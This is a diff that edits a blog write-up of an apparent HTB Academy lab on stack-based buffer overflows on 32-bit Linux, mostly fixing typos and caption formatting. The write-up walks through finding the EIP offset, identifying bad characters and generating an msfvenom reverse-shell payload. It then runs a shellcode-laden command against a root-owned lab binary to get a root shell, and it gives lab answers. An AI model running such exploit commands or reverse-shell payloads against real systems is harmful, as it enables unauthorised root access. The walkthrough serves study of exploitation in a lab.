@@ -69,7 +69,7 @@ other tool, same for any other pieces of information obtained from the binary.
 *
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p001_01.png)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### Take Control of EIP
@@ -81,10 +81,10 @@ other tool, same for any other pieces of information obtained from the binary.
 
 #### Technical Methodology & Exploit Execution:
 
-lets look the registers info shown in the section's guide:
+let's look the registers info shown in the section's guide:
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p002_01.png)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 
 ### Determine the Length for Shellcode
@@ -102,7 +102,7 @@ The NOPs (no operation instruction) size is 100 bytes, and the shellcode is 150
 bytes. Together – 250 bytes.
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p003_01.png)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 
 ### Identification of Bad Characters
@@ -124,7 +124,7 @@ to enter the target machine.
 in it – we have the bow binary:
 
 
-Lets analyze it with gdb:
+Let's analyze it with gdb:
 ```bash
 gdb ./bow
 ```
@@ -134,10 +134,10 @@ Now, based on previous sections – we know the function that does the heavy
 lifting (input handling) is 'bowfunc' – we will set breakpoint in it:
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p004_01.png)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 
 break bowfunc
@@ -166,13 +166,13 @@ The string of '0x55' starts after the marked red arrow.
 *
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 
 Our payload starts here
@@ -192,13 +192,13 @@ In the cyan markings – are the binary un-accepted bytes (bad characters) –
 Which makes the final result as '\x00\x09\x0a\x20' as un-accepted characters.
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p006_02.jpg)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.3 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p006_03.jpg)
-*_Figure 6.3 — Lab execution and output verification (Page 6)_*
+*Figure 6.3 — Lab execution and output verification (Page 6)*
 
 
 ### Generating Shellcode
@@ -222,10 +222,10 @@ Hit 'enter' (return) on prompt to continue..
 And on field 'stack' – we get the size.
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 
 ### Capstone: Skills Assessment
@@ -246,13 +246,18 @@ ssh htb-student@<target-IP>
 in it – we see 2 files:
 
 
-Lets examine the 'leave_msg' file using the 'file' command:
+Let's examine the 'leave_msg' file using the 'file' command:
 file leave_msg
 
 
-Question: How many bytes in total must be sent before reaching EIP?
-Answer: 2060
-Method: For that, we will need to run 'leave_msg' with big specialized payload,
+> **Lab Question**: How many bytes in total must be sent before reaching EIP?
+>
+> **Flag / Answer**: `2060`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+For that, we will need to run 'leave_msg' with big specialized payload,
 with GDB.
 We will start with creating the payload – for that we will use the tool
 'pattern_create.rb', which is designated to create specialized patterned
@@ -263,10 +268,10 @@ We will need to create pattern in length long enough to induce segmentation
 fault in the execution – for our case – payload of length 2100 bytes will suffice:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p008_01.jpg)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 
 /usr/share/metasploit-
@@ -275,14 +280,14 @@ pattern.txt
 The payload was outputted to a file 'pattern.txt':
 
 
-Lets read it:
+Let's read it:
 
 *
 *
 
 
 Ok, we have the payload ready.
-Lets start the 'leave_msg' execution woith gdb, we will use the '-q'  flag to
+Let's start the 'leave_msg' execution with gdb, we will use the '-q'  flag to
 suppress intro message:
 ```bash
 gdb -q ./leave_msg
@@ -298,16 +303,16 @@ r3Cr4Cr5Cr6Cr7Cr8Cr9'")
 *most of the payload was snipped out due to length. *
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p009_03.jpg)
-*_Figure 9.3 — Lab execution and output verification (Page 9)_*
+*Figure 9.3 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.4 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p009_04.jpg)
-*_Figure 9.4 — Lab execution and output verification (Page 9)_*
+*Figure 9.4 — Lab execution and output verification (Page 9)*
 
 
 *
@@ -328,17 +333,17 @@ framework/tools/exploit/pattern_offset.rb -q 0x37714336
 The way the tools works together – is that the payload somewhere overruns
 the EIP register, and the 'pattern_offset' can determine the required offset by
 the overrun EIP value.
-Meaning 'normal' patyloads like 'print '\x55' * 2200' (220 bytes of 'x55') will
+Meaning 'normal' payloads like 'print '\x55' * 2200' (220 bytes of 'x55') will
 not work.
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 > **Lab Question (Page 11)**: Submit the size of the stack space after overwriting the EIP as the answer . (Format: 0x00000)
@@ -356,10 +361,10 @@ and look for the stack:
 *
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 
 > **Lab Question (Page 12)**: Read the file "/root/flag.txt" and submit the content as the answer.
@@ -369,7 +374,7 @@ and look for the stack:
 
 #### Technical Methodology & Exploit Execution:
 
-First, lets set the listener, we will run it on the target machine,
+First, let's set the listener, we will run it on the target machine,
 listening on port 4444:
 ```bash
 nc -lnvp 4444
@@ -392,17 +397,17 @@ objdump -d leave_msg
 The function is 'leavemsg'.
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 
-Now, lets identify the bad characters which should not be in our shellcode –
-first lets run (or re-run) the 'leave_msg' with gdb, and set breakpoint in
+Now, let's identify the bad characters which should not be in our shellcode –
+first let's run (or re-run) the 'leave_msg' with gdb, and set breakpoint in
 'leavemsg':
 break leavemsg
 
@@ -418,7 +423,7 @@ bytes required to get to the EIP , determined in the first question. And 256 is 
 amount of bad characters. At the end – are the 4 bytes of representing the EIP,
 marked by x66.
 
-Then lets view the memory (2060 bytes + some extra to see some of the bytes
+Then let's view the memory (2060 bytes + some extra to see some of the bytes
 before and after the relevant bytes, we will view 2015 bytes):
 x/2150xb $esp+500
 
@@ -426,27 +431,31 @@ x/2150xb $esp+500
 (the red arrow marks the buffer beginning)
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.3 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p013_03.jpg)
-*_Figure 13.3 — Lab execution and output verification (Page 13)_*
+*Figure 13.3 — Lab execution and output verification (Page 13)*
 
 
 *
 *
 
-In this sreenshot the bad characters start – we can see that the bad characters
+In this screenshot the bad characters start – we can see that the bad characters
 are: '\x00\x09\x0a\x20'
 *
 *
 
 *end of bad characters, start of EIP , marked by the 0x66 for the next 4 bytes.
 
-Now that we have the bad characters, lets construct the shellcode:
+Now that we have the bad characters, let's construct the shellcode:
+
+```bash
 msfvenom -p linux/x86/shell_reverse_tcp lhost=127.0.0.1
+```
+
 lport=4444 --format c --arch x86 --platform linux --bad-
 chars "\x00\x09\x0a\x20" --out shellcode
 
@@ -454,16 +463,16 @@ chars "\x00\x09\x0a\x20" --out shellcode
 We have the shellcode, with payload size of 95 bytes.
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p014_03.jpg)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
-Lets read it:
+Let's read it:
 ```bash
 cat shellcode
 ```
@@ -483,9 +492,8 @@ For that, we will need to run the binary with the payload in gdb:
 ```bash
 run $(python -c 'print "\x55" * (2060 - 95) +
 "\xd9\xc1\xba\xca\x11\xc3\x8b\xd9\x74\x24\xf4\x58\x33\xc9\xb
-1\x12\x83\xe8\xfc\x31\x50\x13\x03\x9a\x02\x21\x7e\x2b\xfe\x5
+1\x12\x83\xe8\xfc\x31\x50\x13\x03\x9a\x02\x21\x7e\x2b\xfe\x5 2\x62\x18\x43\xce\x0f\x9c\xca\x11\x7f\xc6\x01\x51\x13\x5f\x2
 ```
-2\x62\x18\x43\xce\x0f\x9c\xca\x11\x7f\xc6\x01\x51\x13\x5f\x2
 a\x6d\xd9\xdf\x03\xeb\x18\xb7\xec\x0b\xdb\x46\x7b\x0e\xdb\x5
 9\x27\x87\x3a\xe9\xb1\xc7\xed\x5a\x8d\xeb\x84\xbd\x3c\x6b\xc
 4\x55\xd1\x43\x9a\xcd\x45\xb3\x73\x6f\xff\x42\x68\x3d\xac\xd
@@ -494,10 +502,10 @@ as you notice – the buffer (\x55) fize is the offset size to the EIP (2060),
 subtracted with the payload size (95).
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 
-Lets view the memory:
+Let's view the memory:
 x/2150xb $esp+500
 
 
@@ -506,13 +514,13 @@ Buffer start
 *
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p016_02.jpg)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.3 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p016_03.jpg)
-*_Figure 16.3 — Lab execution and output verification (Page 16)_*
+*Figure 16.3 — Lab execution and output verification (Page 16)*
 
 
 *between the red arrows – the shellcode payload (the msfvenom reverse
@@ -537,22 +545,23 @@ for the case the return address contains one of the forbidden bytes
 
 Now that we have the return address, we will replace the '"\x66" * 4' with it,
 and we will executable the binary with our payload, without GDB:
-./leave_msg $(python -c 'print "\x55" * (2060 - 95) +
-"\xd9\xc1\xba\xca\x11\xc3\x8b\xd9\x74\x24\xf4\x58\x33\xc9\xb
-1\x12\x83\xe8\xfc\x31\x50\x13\x03\x9a\x02\x21\x7e\x2b\xfe\x5
-2\x62\x18\x43\xce\x0f\x9c\xca\x11\x7f\xc6\x01\x51\x13\x5f\x2
+
+```bash
+./leave_msg $(python -c 'print "\x55" * (2060 - 95) + "\xd9\xc1\xba\xca\x11\xc3\x8b\xd9\x74\x24\xf4\x58\x33\xc9\xb 1\x12\x83\xe8\xfc\x31\x50\x13\x03\x9a\x02\x21\x7e\x2b\xfe\x5 2\x62\x18\x43\xce\x0f\x9c\xca\x11\x7f\xc6\x01\x51\x13\x5f\x2
+```
+
 a\x6d\xd9\xdf\x03\xeb\x18\xb7\xec\x0b\xdb\x46\x7b\x0e\xdb\x5
 9\x27\x87\x3a\xe9\xb1\xc7\xed\x5a\x8d\xeb\x84\xbd\x3c\x6b\xc
 4\x55\xd1\x43\x9a\xcd\x45\xb3\x73\x6f\xff\x42\x68\x3d\xac\xd
 d\x8e\x71\x59\x13\xd0" + "\x3f\xd7\xff\xff"')
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p017_01.jpg)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 
 The execution seemingly get stuck…
 
-Lets look at the netcat listner:
+Let's look at the netcat listener:
 
 We have a shell!
 
@@ -561,22 +570,22 @@ We have a shell!
 *note – the reason the shell is a root shell is because 'leave_msg' runs with
 root permissions, and owned by root. *
 
-Lets proceed to take the flag:
+Let's proceed to take the flag:
 
 
 *note – this video assisted me a lot with this question. *
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.4 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/stack-based-buffer-overflows-on-linux-x86/p018_04.jpg)
-*_Figure 18.4 — Lab execution and output verification (Page 18)_*
+*Figure 18.4 — Lab execution and output verification (Page 18)*
 
 
 ---
